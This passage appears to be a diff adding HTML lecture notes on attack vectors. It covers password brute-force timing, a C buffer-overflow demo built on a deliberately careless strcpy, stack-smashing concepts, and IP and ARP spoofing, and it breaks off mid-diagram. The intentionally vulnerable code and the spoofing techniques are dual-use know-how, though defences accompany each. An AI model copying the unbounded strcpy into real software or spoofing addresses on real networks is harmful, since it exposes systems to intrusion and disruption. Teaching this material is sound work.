+<div class="calc" id="pwcalc">
+<h4>Brute-force time calculator</h4>
+<label>Alphabet \(N\):
+<select id="pwN">
+<option value="10">10 — digits only</option>
+<option value="26">26 — lowercase</option>
+<option value="52">52 — upper + lower</option>
+<option value="62" selected>62 — letters + digits</option>
+<option value="94">94 — all printable ASCII</option>
+</select></label>
+<label>Length \(L\): <input type="number" id="pwL" value="8" min="1" max="30"></label>
+<label>Guess rate \(R\):
+<select id="pwR">
+<option value="10">10 /s — online, throttled</option>
+<option value="1000">1 000 /s — online, no throttling</option>
+<option value="10000000000" selected>10¹⁰ /s — offline, GPU, fast hash</option>
+<option value="1000000000000">10¹² /s — offline, large cracking rig</option>
+</select></label>
+<div class="out" id="pwOut"></div>
+</div>
+<div class="box extra"><span class="lbl">Beyond the slide: defences</span>
+Long passphrases (length grows the exponent), multi-factor authentication (a cracked password alone is not enough), account lockout and rate limiting (turns online attacks into 10 guesses/s or fewer), storing passwords with <b>salted, deliberately slow</b> hashes such as bcrypt or Argon2 (lowers offline \(R\) by many orders of magnitude), and replacing plaintext protocols with encrypted ones (SSH instead of telnet, HTTPS instead of HTTP).</div>
+</section>
+
+<!-- ============ PART C ============ -->
+<h2 class="part-title">Part C — Attack vectors (2/X): buffer overflow</h2>
+
+<section id="bo">
+<h2>7. Buffer overflow: the idea <span class="pg">p. 6</span></h2>
+<div class="box slide"><span class="lbl">Slide: Attack Vectors (2/X)</span>
+<ul>
+<li>Buffer Overflows
+ <ul><li>Memory locations in a system to store data generally with predefined amount of finite data</li>
+ <li>Storing larger data than the size of allocated buffer and violating the data in other memory locations</li>
+ <li>Inject the pointer to the malicious (attacking) code</li>
+ <li>Stack vs. Heap</li>
+ <li>Let's take an example</li></ul></li></ul></div>
+<p>Each bullet, unpacked:</p>
+<ol>
+<li><b>A buffer</b> is a block of memory reserved to hold data, with a <b>fixed, finite size</b> chosen in advance. For example, <code>char name[8];</code> reserves exactly 8 bytes.</li>
+<li><b>Overflow</b>: in C/C++, nothing stops a program from writing more than 8 bytes there. Arrays carry no length information at runtime, and functions such as <code>strcpy</code>, <code>gets</code>, <code>strcat</code> and <code>sprintf</code> copy until the source ends, not until the destination is full. The extra bytes go into <b>whatever is next in memory</b>, such as other variables or control data, which "violates the data in other memory locations".</li>
+<li><b>Inject the pointer to the malicious code</b>: this is how an overflow becomes an attack. Some of the memory near a stack buffer holds a <b>return address</b>, the address the CPU jumps to when the function finishes. If the attacker's oversized input overwrites it with an address they choose, for example the address of code they also put in the input, then the function "returns" into the attacker's code (§14).</li>
+<li><b>Stack vs heap</b>: the two places a buffer can live (§8). Both can overflow, but the consequences differ.</li>
+</ol>
+</section>
+
+<section id="stackheap">
+<h2>8. Stack vs heap <span class="pg">p. 6</span></h2>
+<p>The slide shows two small code boxes:</p>
+<div class="grid2">
+<div><pre><code><span class="cmt">// Stack</span>
+int a = 30; int b = 50;</code></pre>
+<p><code>a</code> and <code>b</code> are <b>local variables</b>. They live in the current function's <b>stack frame</b>, which is created automatically when the function is called and freed when it returns. Their size is fixed at compile time.</p></div>
+<div><pre><code><span class="cmt">// Heap</span>
+int *a = malloc(sizeof(int));
+int *b = malloc(sizeof(int));
+*a = 30; *b = 50;</code></pre>
+<p>Here <code>a</code> and <code>b</code> are <b>pointers</b> (the pointers themselves are still on the stack). The integers 30 and 50 are stored in memory taken from the <b>heap</b> with <code>malloc</code>. Heap memory stays allocated until <code>free()</code> is called, and its size can be chosen at runtime.</p></div>
+</div>
+<div class="tablewrap"><table>
+<tr><th></th><th>Stack</th><th>Heap</th></tr>
+<tr><td>Allocated by</td><td>Compiler, automatically on function call</td><td>Programmer, <code>malloc</code>/<code>new</code></td></tr>
+<tr><td>Lifetime</td><td>Until the function returns</td><td>Until <code>free</code>/<code>delete</code></td></tr>
+<tr><td>Also stores</td><td><b>Return addresses</b>, saved frame pointers</td><td>Allocator bookkeeping (chunk headers, free-list pointers)</td></tr>
+<tr><td>Overflow consequence</td><td><b>Stack smashing</b>: overwrite neighbouring locals and the return address, which leads directly to control of execution</td><td><b>Heap overflow</b>: overwrite the next chunk's data or allocator metadata, or function pointers stored in heap objects. Harder to exploit, but still possible.</td></tr>
+</table></div>
+<p>The example that follows uses <b>stack</b> arrays: <code>char a[8], b[8], c[8]</code> are locals in <code>main</code>.</p>
+</section>
+
+<section id="r1">
+<h2>9. Buffer overflow recipe (1/4): prepare a line of careless code <span class="pg">p. 7</span></h2>
+<pre><code>#include &lt;stdio.h&gt;
+#include &lt;string.h&gt;
+
+int main(int argc, char **argv) {
+
+        char a[8]="0123456\0", <b>b[8]</b>, c[8]="ABCDEFG\0";
+
+        printf("BEFORE a[]=%s\n", a);
+        printf("BEFORE c[]=%s\n", c);
+
+        <b>strcpy(b, "00000000abcdefgh11111111");</b>   <span class="cmt">// ← "Careless"</span>
+
+        printf("AFTER  a[]=%s\n", a);
+        printf("AFTER  b[]=%s\n", b);
+        printf("AFTER  c[]=%s\n", c);
+
+        return(0);
+}</code></pre>
+<p>Line by line:</p>
+<ul>
+<li>Three stack arrays, each <b>8 bytes</b>. <code>a</code> holds <code>"0123456"</code> + NUL, <code>c</code> holds <code>"ABCDEFG"</code> + NUL, and <code>b</code> is <b>uninitialised</b> (highlighted on the slide).</li>
+<li>The program prints <code>a</code> and <code>c</code> before the copy.</li>
+<li><b>The careless line</b>: <code>strcpy(b, "00000000abcdefgh11111111")</code>. <code>strcpy</code> copies the source byte by byte until (and including) its terminating NUL. It has <b>no idea how big <code>b</code> is</b>. The source is 8 + 8 + 8 = 24 characters, so it writes
+\[ 24 \text{ chars} + 1 \text{ NUL} = 25 \text{ bytes into an 8-byte buffer} \;\Rightarrow\; 17 \text{ bytes overflow.} \]</li>
+<li>It then prints all three arrays again.</li>
+</ul>
+<div class="box extra"><span class="lbl">Beyond the slide: the <code>"0123456\0"</code> initialiser</span>
+The literal <code>"0123456\0"</code> is 7 digits + an explicit <code>\0</code> + the implicit NUL the compiler adds = 9 bytes. C allows a <code>char[8]</code> to be initialised from a literal whose characters (not counting the implicit NUL) fit exactly in 8, and drops the implicit NUL. So <code>a</code> ends up as exactly <code>'0','1',…,'6','\0'</code>, a valid string. The explicit <code>\0</code> is redundant but harmless.</div>
+</section>
+
+<section id="r2">
+<h2>10. Buffer overflow recipe (2/4): compile and execute <span class="pg">p. 8</span></h2>
+<div class="term"><span class="pr">$</span> gcc BufferOverflow.c -o BufferOverflow
+<span class="pr">$</span> ./BufferOverflow
+BEFORE a[]=0123456
+BEFORE c[]=ABCDEFG
+AFTER  a[]=0123456
+AFTER  b[]=00000000abcdefgh11111111   <span class="hl2">← Shouldn't happen</span>
+AFTER  c[]=11111111                   <span class="hl2">← Oops…..</span></div>
+<p>Notice that the program <b>did not crash and gave no error</b>. That is what makes buffer overflows dangerous: memory was silently corrupted.</p>
+<ul>
+<li><b><code>b[]</code> prints all 24 characters</b> ("Shouldn't happen"). An 8-byte array cannot hold a 24-character string, but <code>printf("%s")</code> just starts at <code>b</code> and reads until it finds a NUL. That NUL is the 25th byte counting from <code>b</code>, so it prints straight past the end of <code>b</code>.</li>
+<li><b><code>c[]</code> changed from <code>ABCDEFG</code> to <code>11111111</code></b> ("Oops"). The program <b>never touched <code>c</code> on purpose</b>. The overflow from <code>b</code> ran into <code>c</code>'s memory and overwrote it. If <code>c</code> had been a password, a permission flag or a function pointer, the attacker could have set it to any value.</li>
+<li><b><code>a[]</code> is unchanged.</b> Why <code>a</code> survived and <code>c</code> did not is answered on the next slides by printing the addresses.</li>
+</ul>
+</section>
+
+<section id="r3">
+<h2>11. Buffer overflow recipe (3/4): revisiting the code <span class="pg">p. 9</span></h2>
+<pre><code>char a[8]="0123456\0", b[8]=<b>"WINDOWS\0"</b>, c[8]="ABCDEFG\0";
+
+printf("BEFORE a[]=%s, <b>%p</b>\n", a, <b>a</b>);
+printf("BEFORE b[]=%s, <b>%p</b>\n", b, <b>b</b>);
+printf("BEFORE c[]=%s, <b>%p</b>\n", c, <b>c</b>);
+
+strcpy(b, "00000000abcdefgh11111111");
+<span class="cmt">/* AFTER prints as before */</span></code></pre>
+<p>There are two changes:</p>
+<ol>
+<li><code>b</code> is now initialised to <code>"WINDOWS"</code> + NUL, so its "before" state is visible.</li>
+<li><b>"Checking the address of pointer"</b>: <code>%p</code> prints a pointer. An array name used in an expression turns into the address of its first byte, so <code>printf("%p", a)</code> prints <b>where <code>a</code> lives in memory</b>. This lets us draw the memory layout.</li>
+</ol>
+</section>
+
+<section id="r4">
+<h2>12. Buffer overflow recipe (4/4): what happens in memory <span class="pg">p. 10–11</span></h2>
+<div class="term"><span class="pr">$</span> gcc BufferOverflow.c -o BufferOverflow
+<span class="pr">$</span> ./BufferOverflow
+BEFORE a[]=0123456, 0x7fff88b27400
+BEFORE b[]=WINDOWS, 0x7fff88b27410
+BEFORE c[]=ABCDEFG, 0x7fff88b27420
+AFTER  a[]=0123456
+AFTER  b[]=00000000abcdefgh11111111
+AFTER  c[]=11111111</div>
+<p>From the addresses (the slides abbreviate them to the last four hex digits):</p>
+<ul>
+<li><code>a</code> starts at <b>0x…7400</b>, <code>b</code> at <b>0x…7410</b>, <code>c</code> at <b>0x…7420</b>.</li>
+<li>They are <b>0x10 = 16 bytes apart</b>, even though each is only 8 bytes long. The compiler aligned each array to a 16-byte boundary, which leaves <b>8 bytes of unused padding</b> after each one.</li>
+<li><code>a</code> is at the <b>lowest</b> address and <code>c</code> at the highest. <code>strcpy</code> writes to <b>increasing</b> addresses from <code>b</code>. It can therefore reach <code>c</code>, which is above <code>b</code>, but never <code>a</code>, which is below. <b>That is why <code>a</code> survived.</b></li>
+</ul>
+
+<p>The memory maps on the two slides (columns are the low hex digit of the address; <span class="sw" style="background:var(--ok-soft)"></span><code>a</code>, <span class="sw" style="background:var(--accent-soft)"></span><code>b</code>, <span class="sw" style="background:var(--surface2)"></span><code>c</code>, "·" = padding with unknown content):</p>
+<h4>BEFORE <span class="pg">p. 10</span></h4>
+<div class="tablewrap" id="memBefore"></div>
+<h4>AFTER <span class="pg">p. 11</span></h4>
+<div class="tablewrap" id="memAfter"></div>
+
+<p>Now every output line can be explained byte by byte. <code>strcpy(b, …)</code> starts writing at 0x7410:</p>
+<div class="tablewrap"><table>
+<tr><th>Bytes written</th><th>Addresses</th><th>What lived there</th><th>Effect</th></tr>
+<tr><td><code>00000000</code></td><td>0x7410–0x7417</td><td><code>b</code> itself</td><td>Legitimate part of the copy: <code>b</code>'s 8 bytes are now all <code>'0'</code>. "WINDOWS" is gone, including its NUL.</td></tr>
+<tr><td><code>abcdefgh</code></td><td>0x7418–0x741F</td><td>Padding</td><td>Already an overflow, but it hits unused bytes, so nothing visible breaks <em>yet</em>.</td></tr>
+<tr><td><code>11111111</code></td><td>0x7420–0x7427</td><td><b><code>c</code></b></td><td><code>"ABCDEFG\0"</code> is overwritten by <code>'1'</code>×8.</td></tr>
+<tr><td><code>\0</code></td><td>0x7428</td><td>Padding after <code>c</code></td><td>The terminating NUL ends up just past <code>c</code>.</td></tr>
+</table></div>
+<ul>
+<li><b>Printing <code>b</code></b> starts at 0x7410. The first NUL is at 0x7428, so it prints all 24 characters.</li>
+<li><b>Printing <code>c</code></b> starts at 0x7420 and reads eight <code>'1'</code>s, then the NUL at 0x7428, giving <code>11111111</code>.</li>
+<li><b>Printing <code>a</code></b> starts at 0x7400. Nothing there was touched, so it still prints <code>0123456</code>.</li>
+</ul>
+<div class="box note"><span class="lbl">Slide errors and details to watch</span>
+<ul>
+<li>In the BEFORE table, row 7410 shows <code>W I N D W S \0</code>. It should be <code>W I N D O W S \0</code> (8 bytes, 0x7410–0x7417). The "O" is missing.</li>
+<li>The AFTER table stops at 0x7427 and does not show the <b>25th byte</b>, the terminating NUL written at 0x7428. That NUL is why <code>c</code> prints as exactly <code>11111111</code>.</li>
+<li>The exact layout (order, 16-byte spacing, whether arrays are reordered) <b>depends on the compiler and its flags</b>. Modern GCC with <code>-fstack-protector</code> may lay the arrays out differently, and if the overflow reached the canary it would abort with <code>*** stack smashing detected ***</code>. The demo shows what <em>can</em> happen. Formally the behaviour is <b>undefined</b>.</li>
+</ul></div>
+</section>
+
+<section id="sim">
+<h2>13. Try it: buffer overflow simulator</h2>
+<p>This reproduces the slide's memory layout (<code>a</code>@0x7400, <code>b</code>@0x7410, <code>c</code>@0x7420, each followed by 8 padding bytes). Type the string to pass to <code>strcpy(b, …)</code> and see which bytes get overwritten and what each <code>printf</code> would print. Overwritten cells have an outline, and cells <b>outside</b> <code>b</code> are shown in red.</p>
+<div class="calc">
+<div class="btnrow">
+<button type="button" data-s="00000000abcdefgh11111111">Slide's string (24 chars)</button>
+<button type="button" data-s="HELLO">"HELLO" (fits)</button>
+<button type="button" data-s="01234567">"01234567" (exactly 8: NUL overflows)</button>
+<button type="button" data-s="00000000abcdefgh">16 chars (NUL lands on c[0])</button>
+<button type="button" data-s="00000000abcdefgh11111111XXXXXXXXYYYY">36 chars (beyond c)</button>
+</div>
+<label>strcpy(b, "<input type="text" id="simIn" maxlength="60" value="00000000abcdefgh11111111" spellcheck="false">")</label>
+<div class="tablewrap" id="simMem"></div>
+<div class="term" id="simOut"></div>
+<div class="out" id="simNote"></div>
+</div>
+<p>Things to try and notice:</p>
+<ul>
+<li><b>"01234567"</b>: the 8 characters fit, but the NUL is the 9th byte and lands in padding at 0x7418. Nothing visible breaks <em>this time</em>, but it is still an overflow. Without the padding, it would have zeroed the first byte of whatever came next.</li>
+<li><b>16 characters</b>: the NUL lands on <code>c[0]</code>, so <code>c</code> becomes the <b>empty string</b>. A single NUL byte is enough to change another variable.</li>
+<li><b>36 characters</b>: the write goes past everything shown. On a real stack those bytes include saved registers and the <b>return address</b> (§14).</li>
+</ul>
+</section>
+
+<section id="exploit">
+<h2>14. From "Oops" to attack: injecting a pointer to malicious code <span class="pg">p. 6</span></h2>
+<p>The demo only overwrote another variable. Real attackers aim the overflow at the <b>return address</b>, the third bullet on p. 6. A simplified stack frame (stack grows downward toward lower addresses, while buffers fill upward):</p>
+<figure>
+<svg viewBox="0 0 640 300" role="img" aria-label="Stack frame: buffer at low address, then saved frame pointer and return address above; overflow overwrites return address">
+<defs><marker id="mE" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead2"/></marker></defs>
+<text x="110" y="30" text-anchor="end" font-size="12" class="muted">higher addresses</text>
+<text x="110" y="270" text-anchor="end" font-size="12" class="muted">lower addresses</text>
+<rect x="130" y="15" width="240" height="44" class="bx"/><text x="250" y="42" text-anchor="middle">caller's frame / arguments</text>
+<rect x="130" y="65" width="240" height="44" class="bxo"/><text x="250" y="92" text-anchor="middle" font-weight="700">return address</text>
+<rect x="130" y="115" width="240" height="44" class="bx"/><text x="250" y="142" text-anchor="middle">saved frame pointer</text>
+<rect x="130" y="165" width="240" height="44" class="bx"/><text x="250" y="192" text-anchor="middle">other locals (e.g. c)</text>
+<rect x="130" y="215" width="240" height="64" class="bxa"/><text x="250" y="243" text-anchor="middle" font-weight="700">char buf[8]</text><text x="250" y="263" text-anchor="middle" font-size="12" class="muted">buf[0] at the bottom</text>
+<line x1="400" y1="270" x2="400" y2="72" class="arr2" marker-end="url(#mE)"/>
+<text x="415" y="150" font-size="13">strcpy writes upward:</text>
+<text x="415" y="168" font-size="13">buf[0] … buf[7], then</text>
+<text x="415" y="186" font-size="13">locals, frame pointer,</text>
+<text x="415" y="204" font-size="13" class="hl">then the return address</text>
+</svg>
+<figcaption>The classic stack-smashing layout (simplified; real frames vary by architecture and compiler).</figcaption>
+</figure>
+<p>The attacker builds an input that does three things:</p>
+<ol>
+<li>contains <b>machine code</b> they want to run (historically called <em>shellcode</em>, because it typically starts a shell);</li>
+<li>is long enough to fill the buffer and everything up to the return address;</li>
+<li>overwrites the return address with a <b>pointer back into their own input</b>, where the code sits.</li>
+</ol>
+<p>When the function executes <code>ret</code>, the CPU jumps to the attacker's code, which runs with the vulnerable program's privileges. If that program is a network server running as root, a single network packet gives a remote root shell. This is why buffer overflows count as both <b>access</b> and <b>DoS</b> attacks: a badly aimed overflow crashes the program, and a well-aimed one takes control of it.</p>
+<div class="box extra"><span class="lbl">Beyond the slide: modern defences</span>
+<ul>
+<li><b>Bounds-checked code</b>: <code>strncpy</code>/<code>strlcpy</code>/<code>snprintf</code>, never <code>gets</code>. Memory-safe languages such as Rust, Go and Java prevent the bug entirely.</li>
+<li><b>Stack canaries</b> (<code>-fstack-protector</code>): a random value placed before the return address and checked before <code>ret</code>. If it has changed, the program aborts.</li>
+<li><b>NX / DEP</b>: stack and heap are marked non-executable, so injected code cannot run.</li>
+<li><b>ASLR</b>: stack, heap and library addresses are randomised on every run, so the attacker cannot know which address to inject. (The slide's address <code>0x7fff88b27400</code> would be different on each run with ASLR on.)</li>
+</ul>
+Attackers have answers to each of these (e.g. return-oriented programming against NX), so defences are layered.</div>
+</section>
+
+<!-- ============ PART D ============ -->
+<h2 class="part-title">Part D — Attack vectors (3/X): spoofing and MITM</h2>
+
+<section id="av3">
+<h2>15. Attack vectors (3/X) <span class="pg">p. 12</span></h2>
+<div class="box slide"><span class="lbl">Slide</span>
+<ul>
+<li><b>IP Spoofing</b>: Intruder attempts to disguise itself by pretending to have the source IP address of a trusted host to gain access to specified resources on a trusted network.</li>
+<li><b>ARP Spoofing</b>: An intruder attempts to disguise its source hardware address (MAC address) to impersonate a trusted host.</li>
+<li><b>Man-in-the-middle</b></li>
+</ul></div>
+<p>To <b>spoof</b> is to forge an identity. Both spoofing attacks rely on the same weakness: <b>the protocols do not verify the addresses they carry</b>. A sender writes whatever source IP it wants into the IP header, and a host believes whatever ARP reply it receives. IP spoofing works at <b>layer 3</b>, across the Internet. ARP spoofing works at the <b>layer 2/3 boundary</b>, inside one LAN. Man-in-the-middle is what ARP spoofing (among other techniques) lets an attacker do. Each is covered in detail below.</p>
+</section>
+
+<section id="ip1">
+<h2>16. IP spoofing (1/2): address-based trust <span class="pg">p. 13</span></h2>
+<figure>
+<svg viewBox="0 0 720 300" role="img" aria-label="H1 192.168.0.3 passes the firewall; H2 172.16.0.3 is blocked">
+<defs>
+<marker id="mI1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead"/></marker>
+<marker id="mI2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead2"/></marker></defs>
+<circle cx="70" cy="80" r="30" class="bxa"/><text x="70" y="85" text-anchor="middle" font-weight="700">H1</text>
+<text x="70" y="130" text-anchor="middle" class="hl" font-size="13">192.168.0.3/24</text>
+<circle cx="70" cy="215" r="30" class="bxo"/><text x="70" y="220" text-anchor="middle" font-weight="700">H2</text>
+<text x="70" y="265" text-anchor="middle" font-size="13">172.16.0.3/24</text>
+<ellipse cx="255" cy="150" rx="75" ry="42" class="bx"/><text x="255" y="155" text-anchor="middle">Internet</text>
+<rect x="410" y="120" width="100" height="60" rx="6" class="bx"/><text x="460" y="146" text-anchor="middle" font-size="13">Firewall /</text><text x="460" y="163" text-anchor="middle" font-size="13">router</text>
+<rect x="400" y="18" width="260" height="52" rx="8" class="bxa"/>
+<text x="530" y="40" text-anchor="middle" font-size="12.5" font-weight="700">Allow From 192.168.0.0/24 to ANY</text>
+<text x="530" y="58" text-anchor="middle" font-size="12.5" font-weight="700">Deny ALL</text>
+<line x1="460" y1="70" x2="460" y2="118" class="lnd"/>
+<rect x="600" y="120" width="100" height="60" rx="10" class="bxg"/><text x="650" y="155" text-anchor="middle">Server</text>
+<line x1="98" y1="92" x2="190" y2="132" class="arr"/>
+<line x1="330" y1="140" x2="408" y2="140" class="arr"/>
+<line x1="510" y1="140" x2="597" y2="140" class="arr" marker-end="url(#mI1)"/>
+<text x="555" y="108" text-anchor="middle" font-size="12" class="hl">src 192.168.0.3 ✓</text>
+<line x1="98" y1="203" x2="190" y2="168" class="arr2"/>
+<line x1="330" y1="162" x2="398" y2="162" class="arr2" marker-end="url(#mI2)"/>
+<text x="405" y="168" font-size="22" font-weight="700" fill="var(--accent2)">✗</text>
+<text x="350" y="215" font-size="12" class="halo">src 172.16.0.3 → no allow rule matches → dropped</text>
+</svg>
+<figcaption>Page 13: the firewall trusts packets based only on their source IP address.</figcaption>
+</figure>
+<p>The setup on page 13:</p>
+<ul>
+<li>A server sits behind a firewall/router whose rule set is:
+<pre><code>Allow From 192.168.0.0/24 to ANY
+Deny  ALL</code></pre>
+Rules are checked from top to bottom and the first match wins. Packets whose <b>source</b> address is in 192.168.0.0/24 (192.168.0.0–192.168.0.255) may go anywhere. Everything else hits "Deny ALL" and is dropped.</li>
+<li><b>H1 = 192.168.0.3</b> is inside the trusted range, so its packets pass (green circle on the slide).</li>
+<li><b>H2 = 172.16.0.3</b> is outside the range, so its packets are dropped (red ✗).</li>
+</ul>
+<p>The weakness is that this rule treats an <b>address as proof of identity</b>. But the source address is just a 32-bit field in the IP header that the sender fills in. With raw sockets or tools such as <code>hping3</code>/<code>scapy</code>, H2 can put <code>192.168.0.3</code> there. Routers forward packets by looking only at the <b>destination</b> address. Nothing on the path checks whether the source address is genuine.</p>
+<p>So H2 sends packets with source = 192.168.0.3. The firewall sees a "trusted" address and lets them through to the server. H2 has <b>disguised itself as a trusted host to gain access to resources on a trusted network</b>, which is exactly the slide's definition.</p>
+</section>
+
+<section id="ip2">
+<h2>17. IP spoofing (2/2): the reply goes elsewhere <span class="pg">p. 14</span></h2>
+<figure>
+<svg viewBox="0 0 720 300" role="img" aria-label="H2 forges source 192.168.0.3; packet passes firewall; server's reply is routed to the real H1">
+<defs>
+<marker id="mJ1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead"/></marker>
+<marker id="mJ2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead2"/></marker></defs>
+<circle cx="70" cy="80" r="30" class="bxa"/><text x="70" y="85" text-anchor="middle" font-weight="700">H1</text>
+<text x="70" y="130" text-anchor="middle" font-size="13">192.168.0.3/24</text>
+<circle cx="70" cy="215" r="30" class="bxo"/><text x="70" y="220" text-anchor="middle" font-weight="700">H2</text>
+<text x="70" y="265" text-anchor="middle" class="hl" font-size="13">192.168.0.3/24</text>
+<text x="70" y="282" text-anchor="middle" font-size="11" class="muted">(forged source)</text>
+<ellipse cx="255" cy="150" rx="75" ry="42" class="bx"/><text x="255" y="155" text-anchor="middle">Internet</text>
+<rect x="410" y="120" width="100" height="60" rx="6" class="bx"/><text x="460" y="146" text-anchor="middle" font-size="13">Firewall /</text><text x="460" y="163" text-anchor="middle" font-size="13">router</text>
+<rect x="400" y="18" width="260" height="52" rx="8" class="bxa"/>
+<text x="530" y="40" text-anchor="middle" font-size="12.5" font-weight="700">Allow From 192.168.0.0/24 to ANY</text>
+<text x="530" y="58" text-anchor="middle" font-size="12.5" font-weight="700">Deny ALL</text>
+<line x1="460" y1="70" x2="460" y2="118" class="lnd"/>
+<rect x="600" y="120" width="100" height="60" rx="10" class="bxg"/><text x="650" y="155" text-anchor="middle">Server</text>
+<path d="M98 205 C160 190, 300 168, 408 165" class="arr2"/>
+<line x1="510" y1="165" x2="597" y2="165" class="arr2" marker-end="url(#mJ2)"/>
+<text x="290" y="222" text-anchor="middle" font-size="12" class="halo">① src 192.168.0.3 (forged) ✓ passes</text>
+<path d="M600 132 C520 110, 330 100, 102 82" class="arr" stroke-dasharray="6 4" marker-end="url(#mJ1)"/>
+<text x="112" y="52" font-size="12" class="halo">② reply to 192.168.0.3 → goes to the real H1</text>
+</svg>
+<figcaption>Page 14: H2 forges H1's address. The request gets in, but the reply goes to H1.</figcaption>
+</figure>
+<div class="box slide"><span class="lbl">Slide</span>A return packet may not come to the intruder because Routing in the Internet lets the packet go to a different direction.</div>
+<p>This is the main limitation of IP spoofing. The server answers to the <b>source address it saw</b>, 192.168.0.3. Routing on the Internet sends packets toward the network that really owns 192.168.0.3, which is <b>H1's</b> network, not H2's. The spoofer can <b>send</b> but cannot <b>receive</b>. This is called <b>blind spoofing</b>.</p>
+<p>The consequences:</p>
+<ul>
+<li><b>One-way attacks work well.</b> Anything that does not need a reply (a single UDP command, a flood of packets, a SYN flood) can be spoofed with no problem. This is why DoS floods almost always use spoofed sources: the victim cannot block or trace the attacker by IP.</li>
+<li><b>TCP connections are hard to spoof.</b> To complete the handshake, H2 must send an ACK containing the server's <b>initial sequence number</b> (ISN). That number is in the SYN-ACK, which went to H1. H2 has to <em>guess</em> it. Old systems used predictable ISNs, but modern stacks randomise them, which makes blind TCP spoofing very hard.</li>
+<li>The <b>real</b> H1 receives a SYN-ACK it never asked for, and it objects. That is the next slide.</li>
+</ul>
+</section>
+
+<section id="diag">
+<h2>18. Network diagram: attacker, "attacking victim", victim <span class="pg">p. 15</span></h2>
+<figure>
+<svg viewBox="0 0 720 320" role="img" aria-label="Attacker IP-A sends packet claiming to be IP-C to IP-B; B replies to C; C answers NO">
+<defs>
+<marker id="mD1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead"/></marker>
+<marker id="mD2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead2"/></marker></defs>
+<line x1="40" y1="175" x2="690" y2="175" class="lnd"/>
+<rect x="80" y="70" width="140" height="60" rx="6" class="bx"/><text x="150" y="96" text-anchor="middle" font-weight="700">Attacker</text><text x="150" y="116" text-anchor="middle" class="hl">(IP-A)</text>
+<line x1="150" y1="130" x2="150" y2="175" class="lnd"/>
+<rect x="490" y="60" width="160" height="70" rx="6" class="bxa"/><text x="570" y="88" text-anchor="middle" font-weight="700">Attacking victim</text><text x="570" y="110" text-anchor="middle">(IP-B)</text>
+<line x1="570" y1="130" x2="570" y2="175" class="lnd"/>
+<rect x="300" y="230" width="150" height="70" rx="6" class="bxo"/><text x="375" y="258" text-anchor="middle" font-weight="700">Victim</text><text x="375" y="280" text-anchor="middle">(IP-C)</text>
+<line x1="375" y1="175" x2="375" y2="230" class="lnd"/>
+<line x1="225" y1="95" x2="485" y2="95" class="arr" marker-end="url(#mD1)"/>
+<text x="355" y="62" text-anchor="middle" font-size="12.5">① “Hi, IP-B. I am <tspan class="hl">IP-C</tspan>. Let's talk!”</text>
+<text x="355" y="80" text-anchor="middle" font-size="11.5" class="muted">src = IP-C (forged), dst = IP-B  ·  e.g. TCP SYN</text>
+<line x1="600" y1="135" x2="465" y2="240" class="arr" marker-end="url(#mD1)"/>
+<text x="600" y="222" text-anchor="middle" font-size="12.5" class="halo">② “OK. Let's talk.”</text>
+<text x="600" y="238" text-anchor="middle" font-size="11.5" class="muted halo">SYN-ACK to IP-C</text>
+<line x1="420" y1="228" x2="540" y2="138" class="arr2" marker-end="url(#mD2)"/>
+<text x="488" y="150" text-anchor="end" font-size="12.5" class="halo" fill="var(--accent2)">③ “NO!”</text>
+<text x="488" y="166" text-anchor="end" font-size="11.5" class="muted halo">RST: “I never asked”</text>
+</svg>
+<figcaption>Page 15, with the TCP messages each speech bubble stands for.</figcaption>
+</figure>
+<p>This slide shows the IP-spoofing conversation step by step:</p>
+<ol>
+<li>The <b>Attacker (IP-A)</b> sends B a packet whose source address is forged as <b>IP-C</b>: "Hi, IP-B. I am IP-C. Let's talk!" In TCP this is a <b>SYN</b>.</li>
+<li><b>IP-B</b> believes it and replies to the address it saw: "OK. Let's talk." (a <b>SYN-ACK</b>). The reply goes to <b>C</b>, not to A, as in §17.</li>
+<li><b>IP-C</b> receives a reply to a conversation it never started and answers "NO!". In TCP, a host receiving an unexpected SYN-ACK sends a <b>RST</b> (reset), so B drops the half-open connection.</li>
+</ol>
+<p>Why the boxes have these labels:</p>
+<ul>
+<li><b>B is the "attacking victim".</b> B is a victim because it was tricked. It is also attacking because <em>B</em> is the one sending packets to C. From C's point of view, B is the attacker, and A is invisible. This is a <b>reflection attack</b>: the attacker uses innocent third parties to hit the target and hides behind them. If the reply is much larger than the request (e.g. a 60-byte DNS query producing a 3 000-byte answer), the attack also <b>amplifies</b> the attacker's bandwidth. DNS and NTP amplification DDoS attacks work this way. The Smurf attack (§4) is the ICMP version.</li>
+<li><b>C is the "victim"</b>. Its identity is stolen, and it receives traffic it never asked for. Under a flood, C is the DoS target.</li>
+</ul>
+<div class="box extra"><span class="lbl">Beyond the slide: getting past the "NO!"</span>
+C's RST stops A's spoofed connection. An attacker who really wants to impersonate C therefore first <b>silences C</b>, e.g. by SYN-flooding it so it cannot send the RST. They then <b>guess B's sequence number</b> to send the final ACK blindly. Kevin Mitnick's well-known 1994 attack used this combination of DoS, IP spoofing and sequence-number prediction against a system that trusted a host by IP address. It shows how attacks from this deck get combined.</div>
+</section>
+
+<section id="arp1">
+<h2>19. ARP spoofing (1/2): how ARP normally works <span class="pg">p. 16</span></h2>
+<p>To understand ARP spoofing, first look at what ARP does. On an Ethernet/Wi-Fi LAN, frames are delivered by <b>MAC address</b> (48-bit hardware address), but applications and IP routing use <b>IP addresses</b>. The <b>Address Resolution Protocol</b> maps IP → MAC on the local network.</p>
+<figure>
+<svg viewBox="0 0 720 290" role="img" aria-label="H1 broadcasts ARP request for 192.168.0.1; gateway replies with its MAC A8:66:12:34:56:78">
+<defs>
